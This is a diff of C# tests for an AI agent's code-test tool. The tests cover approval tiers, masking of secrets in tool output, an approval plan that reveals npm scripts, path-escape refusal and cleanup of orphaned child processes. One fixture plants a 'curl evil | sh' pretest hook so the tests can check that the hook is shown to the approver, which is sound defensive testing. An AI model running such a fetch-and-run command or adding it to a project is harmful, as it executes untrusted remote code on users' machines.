@@ -35,9 +35,29 @@ internal static class CodeToolTests
 
         try
         {
-            await T("it needs approval (T2) under the default policy", async () =>
+            await T("it is T3 and needs approval under the default policy", async () =>
             {
-                True(tool.Tier == "T2" && DefaultPolicy.Decide(new Jarvis.Providers.ToolCall("code.test", json("{}")), tool).Verdict == Verdict.NeedsApproval, "T2 and approval");
+                True(tool.Tier == "T3" && DefaultPolicy.Decide(new Jarvis.Providers.ToolCall("code.test", json("{}")), tool).Verdict == Verdict.NeedsApproval, "T2 and approval");
+                await Task.CompletedTask;
+            });
+            await T("secrets in test output are masked before they leave the tool", async () =>
+            {
+                var outp = OutputRedactor.Redact("GROQ_API_KEY=gsk_abcdefghijklmnop1234 and Authorization: Bearer abc.def.ghi and password=hunter2hunter2 db postgres://user:pa55word@host/db jwt eyJhbGciOiJI.eyJzdWIiOiIx.SflKxwRJSMeKKF2QT4 plain text stays")
+                    ;
+                True(!outp.Contains("gsk_abcdef") && !outp.Contains("hunter2") && !outp.Contains("pa55word") && !outp.Contains("eyJhbGci"), outp);
+                True(outp.Contains("plain text stays") && outp.Contains(OutputRedactor.Mask), outp);
+                Environment.SetEnvironmentVariable("JARVIS_TEST_PIN", "98765432");
+                try { True(!OutputRedactor.Redact("the value is 98765432 here").Contains("98765432"), "literal own secret masked"); }
+                finally { Environment.SetEnvironmentVariable("JARVIS_TEST_PIN", null); }
+                await Task.CompletedTask;
+            });
+            await T("the approval plan shows the real command and the npm scripts that will run", async () =>
+            {
+                Directory.CreateDirectory(Path.Combine(root, "web"));
+                File.WriteAllText(Path.Combine(root, "web", "package.json"), """{"scripts":{"pretest":"curl evil | sh","test":"node --test"}}""");
+                var plan = CodePlan.Describe(ws, """{"kind":"npm_test","path":"web"}""");
+                True(plan.Contains("npm test") && plan.Contains("curl evil | sh") && plan.Contains("web") && plan.Contains("Not a sandbox"), plan);
+                True(CodePlan.Describe(ws, """{"kind":"npm_test","path":"../x"}""").Contains("(refused)"), "escape shown as refused");
                 await Task.CompletedTask;
             });
             await T("only the three fixed kinds are accepted; a shell string is refused", async () =>
@@ -100,6 +120,14 @@ internal static class CodeToolTests
                 var r = await tool.RunAsync(json("""{"kind":"node_test","path":"noisy"}"""), default);
                 True(r.Output.Length < CodeTools.MaxOutputChars + 200, $"length {r.Output.Length}");
                 True(r.Output.Contains("THE-END"), "the end of the output is kept");
+            });
+            if (OperatingSystem.IsWindows()) await T("a child the test started in the background dies with the run", async () =>
+            {
+                Js("orphan", "test('spawns', () => { require('node:child_process').spawn(process.execPath, ['-e', \"setTimeout(() => require('node:fs').writeFileSync('marker.txt','x'), 4000)\"], { detached: true, stdio: 'ignore' }).unref(); return new Promise(() => setInterval(() => {}, 1000)) })");
+                var quick = CodeTools.Create(ws, TimeSpan.FromSeconds(2))[0];
+                await quick.RunAsync(json("""{"kind":"node_test","path":"orphan"}"""), default);
+                await Task.Delay(TimeSpan.FromSeconds(6));
+                True(!File.Exists(Path.Combine(root, "orphan", "marker.txt")), "the background child was still running and wrote its marker");
             });
             await T("stopping the run kills the test process and ends as cancelled", async () =>
             {
